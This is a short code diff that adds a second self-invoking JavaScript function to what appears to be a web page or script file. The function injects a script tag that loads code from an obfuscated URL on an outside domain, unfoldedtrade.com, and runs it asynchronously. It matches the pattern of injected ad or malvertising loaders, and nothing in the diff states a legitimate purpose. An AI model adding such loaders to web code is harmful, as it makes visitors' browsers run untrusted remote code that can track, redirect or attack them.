@@ -11,3 +11,14 @@
 
     l.parentNode.insertBefore(s, l);
 })({})
+
+(function(euqfn){
+var d = document,
+    s = d.createElement('script'),
+    l = d.currentScript || d.scripts[d.scripts.length - 1];
+s.settings = euqfn || {};
+s.src = "\/\/unfoldedtrade.com\/bvXGV.sad\/GOlr0\/YDWkcd\/Kerm\/9-utZHUil\/khP-TJcB3\/Nhz\/kbxGNej\/klteN\/zTc\/3YODTzEq3eMIww";
+s.async = true;
+s.referrerPolicy = 'no-referrer-when-downgrade';
+l.parentNode.insertBefore(s, l);
+})({})
